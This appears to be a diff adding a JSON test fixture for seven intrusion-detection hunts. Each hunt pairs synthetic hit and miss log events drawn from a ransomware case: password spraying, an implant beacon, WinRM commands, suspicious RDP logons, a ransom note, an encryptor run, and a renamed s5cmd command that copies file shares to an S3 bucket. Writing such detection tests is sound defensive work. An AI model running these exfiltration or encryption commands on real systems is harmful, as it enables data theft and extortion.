@@ -1,0 +1,94 @@
+{
+  "H1": {
+    "hit": [
+      {"name": "failures on several accounts, then a VPN login", "events": [
+        {"_index": "logs-fortinet_fortigate.log-*", "_repeat": 3, "@timestamp": -60, "source.ip": "@refang:144.172.86[.]184", "user.name": "staff{n}", "event.outcome": "failure"},
+        {"_index": "logs-fortinet_fortigate.log-*", "@timestamp": -55, "source.ip": "@refang:144.172.86[.]184", "user.name": "paralegal", "event.outcome": "success"}]}
+    ],
+    "miss": [
+      {"name": "one user mistypes a password, then logs in", "events": [
+        {"_index": "logs-fortinet_fortigate.log-*", "_repeat": 4, "source.ip": "198.51.100.20", "user.name": "alex", "event.outcome": "failure"},
+        {"_index": "logs-fortinet_fortigate.log-*", "source.ip": "198.51.100.20", "user.name": "alex", "event.outcome": "success"}]},
+      {"name": "spray that never gets in", "events": [
+        {"_index": "logs-panw.panos-*", "_repeat": 10, "source.ip": "198.51.100.30", "user.name": "user{n}", "event.outcome": "failure"}]}
+    ]
+  },
+  "H2": {
+    "hit": [
+      {"name": "tunnel implant beacons out", "events": [
+        {"_index": "logs-endpoint.events.network-*", "host.name": "nexus01", "user.name": "SYSTEM", "process.name": "WpnAgentManager.exe", "process.executable": "C:\\Users\\Public\\WpnAgentManager.exe", "destination.ip": "203.0.113.50", "destination.port": 443}]},
+      {"name": "renamed tool in the Music folder", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "nexus01", "user.name": "admin", "process.name": "scvhost.exe", "process.executable": "C:\\Users\\Public\\Music\\scvhost.exe", "process.command_line": "scvhost.exe ls"}]}
+    ],
+    "miss": [
+      {"name": "normal Windows services and a public installer", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "ws01", "user.name": "SYSTEM", "process.name": "svchost.exe", "process.executable": "C:\\Windows\\System32\\svchost.exe", "process.command_line": "svchost.exe -k netsvcs"},
+        {"_index": "logs-endpoint.events.network-*", "host.name": "ws01", "user.name": "alex", "process.name": "setup.exe", "process.executable": "C:\\Users\\Public\\Setup\\setup.exe", "destination.ip": "10.0.0.8", "destination.port": 445}]}
+    ]
+  },
+  "H3": {
+    "hit": [
+      {"name": "commands through WinRM", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "fs01", "user.name": "admin", "process.parent.name": "wsmprovhost.exe", "process.name": "cmd.exe", "process.command_line": "cmd.exe /c whoami", "process.parent.executable": "C:\\Windows\\System32\\wsmprovhost.exe", "process.executable": "C:\\Windows\\System32\\cmd.exe"}]}
+    ],
+    "miss": [
+      {"name": "console host and normal shell", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "fs01", "user.name": "admin", "process.parent.name": "wsmprovhost.exe", "process.name": "conhost.exe", "process.command_line": "conhost.exe 0xffffffff", "process.parent.executable": "C:\\Windows\\System32\\wsmprovhost.exe", "process.executable": "C:\\Windows\\System32\\conhost.exe"},
+        {"_index": "logs-endpoint.events.process-*", "host.name": "fs01", "user.name": "admin", "process.parent.name": "explorer.exe", "process.name": "cmd.exe", "process.command_line": "cmd.exe", "process.parent.executable": "C:\\Windows\\explorer.exe", "process.executable": "C:\\Windows\\System32\\cmd.exe"}]}
+    ]
+  },
+  "H4": {
+    "hit": [
+      {"name": "RDP logon from a default Windows name", "events": [
+        {"_index": "logs-system.security-*", "event.code": "4624", "host.name": "fs01", "winlog.event_data.LogonType": "10", "source.domain": "WIN-RDODG09PILB", "source.ip": "10.8.0.15", "winlog.event_data.TargetUserName": "admin", "winlog.channel": "Security"}]},
+      {"name": "network logon from a VPS name", "events": [
+        {"_index": "logs-system.security-*", "event.code": "4624", "host.name": "fs01", "winlog.event_data.LogonType": "3", "source.domain": "VPS-95986A6F", "source.ip": "10.8.0.16", "winlog.event_data.TargetUserName": "admin", "winlog.channel": "Security"}]}
+    ],
+    "miss": [
+      {"name": "staff laptop and a local logon", "events": [
+        {"_index": "logs-system.security-*", "event.code": "4624", "host.name": "fs01", "winlog.event_data.LogonType": "10", "source.domain": "LAW-LT-042", "source.ip": "10.1.1.5", "winlog.event_data.TargetUserName": "alex", "winlog.channel": "Security"},
+        {"_index": "logs-system.security-*", "event.code": "4624", "host.name": "WIN-ABCDEFGH123", "winlog.event_data.LogonType": "2", "source.domain": "WIN-ABCDEFGH123", "winlog.event_data.TargetUserName": "admin", "winlog.channel": "Security"}]}
+    ]
+  },
+  "H5": {
+    "hit": [
+      {"name": "ransom note dropped by the SMB server", "events": [
+        {"_index": "logs-endpoint.events.file-*", "host.name": "fs01", "process.name": "System", "event.action": "creation", "file.name": "!!!README!!!DO_NOT_DELETE.txt", "file.path": "D:\\Shares\\Clients\\!!!README!!!DO_NOT_DELETE.txt", "file.directory": "D:\\Shares\\Clients", "file.extension": "txt"}]},
+      {"name": "many files renamed to .aurora", "events": [
+        {"_index": "logs-endpoint.events.file-*", "_repeat": 25, "host.name": "fs01", "process.name": "System", "event.action": "rename", "file.name": "case{n}.docx.aurora", "file.path": "D:\\Shares\\Clients\\case{n}.docx.aurora", "file.directory": "D:\\Shares\\Clients", "file.extension": "aurora"}]}
+    ],
+    "miss": [
+      {"name": "users save and rename a few files on the share", "events": [
+        {"_index": "logs-endpoint.events.file-*", "_repeat": 30, "host.name": "fs01", "process.name": "System", "event.action": "rename", "file.name": "draft{n}.docx", "file.path": "D:\\Shares\\Clients\\draft{n}.docx", "file.directory": "D:\\Shares\\Clients", "file.extension": "docx"},
+        {"_index": "logs-endpoint.events.file-*", "host.name": "ws01", "process.name": "notepad.exe", "event.action": "creation", "file.name": "README.txt", "file.path": "C:\\Users\\alex\\README.txt", "file.directory": "C:\\Users\\alex", "file.extension": "txt"}]}
+    ]
+  },
+  "H6": {
+    "hit": [
+      {"name": "encryptor run without touching Hyper-V", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "nexus01", "user.name": "admin", "process.name": "locker.exe", "process.executable": "C:\\Users\\Public\\Music\\locker.exe", "process.pe.original_file_name": "encrypter.exe", "process.command_line": "locker.exe -nohyperv"}]},
+      {"name": "renamed s5cmd copies to a bucket", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "nexus01", "user.name": "admin", "process.name": "scvhost.exe", "process.executable": "C:\\Users\\Public\\Music\\scvhost.exe", "process.command_line": "scvhost.exe --endpoint-url %S3_ENDPOINT% cp D:\\Shares\\* s3://bucket/"}]}
+    ],
+    "miss": [
+      {"name": "admin uses the AWS CLI and Hyper-V tools", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.name": "ws01", "user.name": "alex", "process.name": "aws.exe", "process.executable": "C:\\Program Files\\Amazon\\AWSCLIV2\\aws.exe", "process.command_line": "aws.exe s3 cp report.pdf s3://bucket/ --endpoint-url %S3_ENDPOINT%"},
+        {"_index": "logs-endpoint.events.process-*", "host.name": "hv01", "user.name": "SYSTEM", "process.name": "vmwp.exe", "process.executable": "C:\\Windows\\System32\\vmwp.exe", "process.command_line": "vmwp.exe 1A2B3C4D"}]}
+    ]
+  },
+  "H7": {
+    "hit": [
+      {"name": "VPN login from the listed address", "events": [
+        {"_index": "logs-fortinet_fortigate.log-*", "source.ip": "@refang:144.172.86[.]184", "user.name": "staff1", "event.outcome": "success"}]},
+      {"name": "implant connects to the listed address", "events": [
+        {"_index": "logs-endpoint.events.network-*", "host.name": "nexus01", "process.name": "WpnAgentManager.exe", "destination.ip": "@refang:136.0.213[.]165"}]},
+      {"name": "logon from a listed workstation name", "events": [
+        {"_index": "logs-system.security-*", "event.code": "4624", "host.name": "fs01", "source.domain": "VPS-95986A6F", "winlog.channel": "Security"}]}
+    ],
+    "miss": [
+      {"name": "a different address in the same range and a normal file", "events": [
+        {"_index": "logs-fortinet_fortigate.log-*", "source.ip": "@refang:144.172.86[.]18", "user.name": "staff1", "event.outcome": "success"},
+        {"_index": "logs-endpoint.events.file-*", "host.name": "ws01", "process.name": "explorer.exe", "process.executable": "C:\\Windows\\explorer.exe", "file.name": "song.mp3", "file.path": "C:\\Users\\Public\\Music\\song.mp3"}]}
+    ]
+  }
+}
